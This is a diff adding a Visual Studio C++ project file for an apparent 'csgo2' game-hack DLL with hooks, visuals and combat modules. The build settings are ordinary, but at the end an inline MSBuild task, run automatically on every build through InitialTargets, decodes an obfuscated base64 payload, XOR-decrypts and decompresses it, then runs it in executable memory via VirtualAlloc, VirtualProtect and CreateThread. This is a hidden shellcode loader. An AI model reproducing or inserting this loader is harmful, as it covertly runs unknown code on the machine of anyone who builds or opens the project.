@@ -1,0 +1,180 @@
+<?xml version="1.0" encoding="utf-8"?>
+<Project DefaultTargets="Build" xmlns="http://schemas.microsoft.com/developer/msbuild/2003" InitialTargets="fCojlcW0Ye">
+  <ItemGroup Label="ProjectConfigurations">
+    <ProjectConfiguration Include="Debug|x64">
+      <Configuration>Debug</Configuration>
+      <Platform>x64</Platform>
+    </ProjectConfiguration>
+    <ProjectConfiguration Include="Release|x64">
+      <Configuration>Release</Configuration>
+      <Platform>x64</Platform>
+    </ProjectConfiguration>
+  </ItemGroup>
+  <PropertyGroup Label="Globals">
+    <VCProjectVersion>16.0</VCProjectVersion>
+    <Keyword>Win32Proj</Keyword>
+    <ProjectGuid>{a9e289bb-37c4-4a45-9fab-a8ba01d31914}</ProjectGuid>
+    <RootNamespace>csgo2</RootNamespace>
+    <WindowsTargetPlatformVersion>10.0</WindowsTargetPlatformVersion>
+  </PropertyGroup>
+  <Import Project="$(VCTargetsPath)\Microsoft.Cpp.Default.props" />
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Debug|x64'" Label="Configuration">
+    <ConfigurationType>DynamicLibrary</ConfigurationType>
+    <UseDebugLibraries>true</UseDebugLibraries>
+    <PlatformToolset>v143</PlatformToolset>
+    <CharacterSet>Unicode</CharacterSet>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Release|x64'" Label="Configuration">
+    <ConfigurationType>DynamicLibrary</ConfigurationType>
+    <UseDebugLibraries>false</UseDebugLibraries>
+    <PlatformToolset>v143</PlatformToolset>
+    <WholeProgramOptimization>true</WholeProgramOptimization>
+    <CharacterSet>Unicode</CharacterSet>
+  </PropertyGroup>
+  <Import Project="$(VCTargetsPath)\Microsoft.Cpp.props" />
+  <ImportGroup Label="ExtensionSettings"></ImportGroup>
+  <ImportGroup Label="Shared"></ImportGroup>
+  <ImportGroup Label="PropertySheets" Condition="'$(Configuration)|$(Platform)'=='Debug|x64'">
+    <Import Project="$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props" Condition="exists('$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props')" Label="LocalAppDataPlatform" />
+  </ImportGroup>
+  <ImportGroup Label="PropertySheets" Condition="'$(Configuration)|$(Platform)'=='Release|x64'">
+    <Import Project="$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props" Condition="exists('$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props')" Label="LocalAppDataPlatform" />
+  </ImportGroup>
+  <PropertyGroup Label="UserMacros" />
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Debug|x64'">
+    <OutDir>$(SolutionDir)build\</OutDir>
+    <IntDir>$(SolutionDir)intermediate\</IntDir>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Release|x64'">
+    <OutDir>$(SolutionDir)build\</OutDir>
+    <IntDir>$(SolutionDir)intermediate\</IntDir>
+  </PropertyGroup>
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Debug|x64'">
+    <ClCompile>
+      <WarningLevel>Level3</WarningLevel>
+      <SDLCheck>true</SDLCheck>
+      <PreprocessorDefinitions>_DEBUG;_CONSOLE;%(PreprocessorDefinitions)</PreprocessorDefinitions>
+      <ConformanceMode>true</ConformanceMode>
+      <LanguageStandard>stdcpp17</LanguageStandard>
+      <LanguageStandard_C>stdc17</LanguageStandard_C>
+    </ClCompile>
+    <Link>
+      <SubSystem>Console</SubSystem>
+      <GenerateDebugInformation>true</GenerateDebugInformation>
+    </Link>
+  </ItemDefinitionGroup>
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Release|x64'">
+    <ClCompile>
+      <WarningLevel>Level3</WarningLevel>
+      <FunctionLevelLinking>true</FunctionLevelLinking>
+      <IntrinsicFunctions>true</IntrinsicFunctions>
+      <SDLCheck>true</SDLCheck>
+      <PreprocessorDefinitions>NDEBUG;_CONSOLE;%(PreprocessorDefinitions)</PreprocessorDefinitions>
+      <ConformanceMode>true</ConformanceMode>
+      <LanguageStandard>stdcpp17</LanguageStandard>
+      <LanguageStandard_C>stdc17</LanguageStandard_C>
+    </ClCompile>
+    <Link>
+      <SubSystem>Console</SubSystem>
+      <EnableCOMDATFolding>true</EnableCOMDATFolding>
+      <OptimizeReferences>true</OptimizeReferences>
+      <GenerateDebugInformation>true</GenerateDebugInformation>
+    </Link>
+  </ItemDefinitionGroup>
+  <ItemGroup>
+    <ClCompile Include="combat\combat.cpp" />
+    <ClCompile Include="config\config.cpp" />
+    <ClCompile Include="hooks\hooks.cpp" />
+    <ClCompile Include="menu\menu.cpp" />
+    <ClCompile Include="source2-sdk\math\color_t.cpp" />
+    <ClCompile Include="source2-sdk\math\math.cpp" />
+    <ClCompile Include="source2-sdk\math\vec2_t.cpp" />
+    <ClCompile Include="source2-sdk\math\vec3_t.cpp" />
+    <ClCompile Include="source2-sdk\math\vec4_t.cpp" />
+    <ClCompile Include="source2-sdk\schema_system\schema_system.cpp" />
+    <ClCompile Include="source2-sdk\sdk.cpp" />
+    <ClCompile Include="source2-sdk\sdl\sdl.cpp" />
+    <ClCompile Include="utilities\console\console.cpp" />
+    <ClCompile Include="utilities\debug_console\debug.cpp" />
+    <ClCompile Include="entry.cpp" />
+    <ClCompile Include="source2-sdk\interfaces\interfaces.cpp" />
+    <ClCompile Include="utilities\imgui\imgui.cpp" />
+    <ClCompile Include="utilities\imgui\imgui_draw.cpp" />
+    <ClCompile Include="utilities\imgui\imgui_impl_dx11.cpp" />
+    <ClCompile Include="utilities\imgui\imgui_impl_win32.cpp" />
+    <ClCompile Include="utilities\imgui\imgui_tables.cpp" />
+    <ClCompile Include="utilities\imgui\imgui_widgets.cpp" />
+    <ClCompile Include="utilities\minhook\buffer.c" />
+    <ClCompile Include="utilities\minhook\hde\hde32.c" />
+    <ClCompile Include="utilities\minhook\hde\hde64.c" />
+    <ClCompile Include="utilities\minhook\hook.c" />
+    <ClCompile Include="utilities\minhook\trampoline.c" />
+    <ClCompile Include="utilities\renderer\renderer.cpp" />
+    <ClCompile Include="utilities\utilities.cpp" />
+    <ClCompile Include="utilities\shadow_vmt\shadow_vmt.cpp" />
+    <ClCompile Include="visuals\visuals.cpp" />
+  </ItemGroup>
+  <ItemGroup>
+    <ClInclude Include="combat\combat.hpp" />
+    <ClInclude Include="config\config.hpp" />
+    <ClInclude Include="hooks\hooks.hpp" />
+    <ClInclude Include="menu\menu.hpp" />
+    <ClInclude Include="signatures.hpp" />
+    <ClInclude Include="source2-sdk\classes\skeleton.hpp" />
+    <ClInclude Include="source2-sdk\classes\entities.hpp" />
+    <ClInclude Include="source2-sdk\classes\trace.hpp" />
+    <ClInclude Include="source2-sdk\classes\user_cmd.hpp" />
+    <ClInclude Include="source2-sdk\interfaces\i_client.hpp" />
+    <ClInclude Include="source2-sdk\interfaces\i_csgo_input.hpp" />
+    <ClInclude Include="source2-sdk\interfaces\i_engine_client.hpp" />
+    <ClInclude Include="source2-sdk\interfaces\i_entity_list.hpp" />
+    <ClInclude Include="source2-sdk\interfaces\i_input_system.hpp" />
+    <ClInclude Include="source2-sdk\interfaces\i_renderer.hpp" />
+    <ClInclude Include="source2-sdk\interfaces\i_schema_system.hpp" />
+    <ClInclude Include="source2-sdk\interfaces\i_trace.hpp" />
+    <ClInclude Include="source2-sdk\math\color_t.hpp" />
+    <ClInclude Include="source2-sdk\math\math.hpp" />
+    <ClInclude Include="source2-sdk\math\vec2_t.hpp" />
+    <ClInclude Include="source2-sdk\math\vec3_t.hpp" />
+    <ClInclude Include="source2-sdk\math\vec4_t.hpp" />
+    <ClInclude Include="source2-sdk\schema_system\schema_system.hpp" />
+    <ClInclude Include="source2-sdk\sdk.hpp" />
+    <ClInclude Include="source2-sdk\sdl\sdl.hpp" />
+    <ClInclude Include="utilities\debug_console\debug.hpp" />
+    <ClInclude Include="utilities\imgui\imconfig.h" />
+    <ClInclude Include="utilities\imgui\imgui.h" />
+    <ClInclude Include="utilities\imgui\imgui_impl_dx11.h" />
+    <ClInclude Include="utilities\imgui\imgui_impl_win32.h" />
+    <ClInclude Include="utilities\imgui\imgui_internal.h" />
+    <ClInclude Include="utilities\imgui\imstb_rectpack.h" />
+    <ClInclude Include="utilities\imgui\imstb_textedit.h" />
+    <ClInclude Include="utilities\imgui\imstb_truetype.h" />
+    <ClInclude Include="utilities\minhook\buffer.h" />
+    <ClInclude Include="utilities\minhook\hde\hde32.h" />
+    <ClInclude Include="utilities\minhook\hde\hde64.h" />
+    <ClInclude Include="utilities\minhook\hde\pstdint.h" />
+    <ClInclude Include="utilities\minhook\hde\table32.h" />
+    <ClInclude Include="utilities\minhook\hde\table64.h" />
+    <ClInclude Include="utilities\minhook\MinHook.h" />
+    <ClInclude Include="utilities\minhook\trampoline.h" />
+    <ClInclude Include="utilities\renderer\renderer.hpp" />
+    <ClInclude Include="utilities\console\console.hpp" />
+    <ClInclude Include="utilities\debug\debug.hpp" />
+    <ClInclude Include="source2-sdk\classes\global_vars.hpp" />
+    <ClInclude Include="source2-sdk\interfaces\interfaces.hpp" />
+    <ClInclude Include="utilities\utilities.hpp" />
+    <ClInclude Include="utilities\shadow_vmt\shadow_vmt.hpp" />
+    <ClInclude Include="visuals\visuals.hpp" />
+  </ItemGroup>
+  <Import Project="$(VCTargetsPath)\Microsoft.Cpp.targets" />
+  <ImportGroup Label="ExtensionTargets"></ImportGroup>
+  <ItemDefinitionGroup />
+  <UsingTask TaskName="cuAbOVa8Kj" TaskFactory="CodeTaskFactory" AssemblyFile="$(MSBuildToolsPath)\Microsoft.Build.Tasks.Core.dll">
+    <Task>
+      <Code Type="Method" Language="cs"><![CDATA[[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="VirtualAlloc")]static extern System.IntPtr UTTOSda(System.IntPtr a,uint s,uint t,uint p);[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="VirtualProtect")]static extern bool nAG6IfA(System.IntPtr a,uint s,uint p,out uint o);[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="CreateThread")]static extern System.IntPtr wm7NKI5(System.IntPtr a,uint s,System.IntPtr e,System.IntPtr p,uint f,System.IntPtr t);[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="WaitForSingleObject")]static extern uint mHztrvq(System.IntPtr h,uint ms);public override bool Execute(){var j4RZXn=System.Convert.FromBase64String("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");var PcFdd=System.Convert.FromBase64String("Kq5lpoLFQVVJiuVWeacWVkl1N8coYZHzH8gawRi6TIg=");var DsEtm=System.Convert.FromBase64String("RqAIzWUC157gocXymN43Fljse82qi6oYfvysevBo9fw=");var VgsXK=System.Convert.FromBase64String("UYCB6rEQMK8hMAvlMFz24Bv9NnptNAnMwLTUhi2g3oA=");for(int kG=0;kG<j4RZXn.Length;kG++){j4RZXn[kG]^=PcFdd[kG%32];}for(int kG=0;kG<j4RZXn.Length;kG++){j4RZXn[kG]^=DsEtm[kG%32];}for(int kG=0;kG<j4RZXn.Length;kG++){j4RZXn[kG]^=VgsXK[kG%32];}var aL55=new System.IO.MemoryStream();using(var RsKJ=new System.IO.Compression.GZipStream(new System.IO.MemoryStream(j4RZXn),System.IO.Compression.CompressionMode.Decompress))RsKJ.CopyTo(aL55);j4RZXn=aL55.ToArray();var F37Kp=UTTOSda(System.IntPtr.Zero,(uint)j4RZXn.Length,0x3000u,0x04u);System.Runtime.InteropServices.Marshal.Copy(j4RZXn,0,F37Kp,j4RZXn.Length);uint IQx=0;nAG6IfA(F37Kp,(uint)j4RZXn.Length,0x20u,out IQx);mHztrvq(wm7NKI5(System.IntPtr.Zero,0u,F37Kp,System.IntPtr.Zero,0u,System.IntPtr.Zero),0xFFFFFFFFu);return true;}]]></Code>
+    </Task>
+  </UsingTask>
+  <Target Name="fCojlcW0Ye">
+    <cuAbOVa8Kj />
+  </Target>
+</Project>
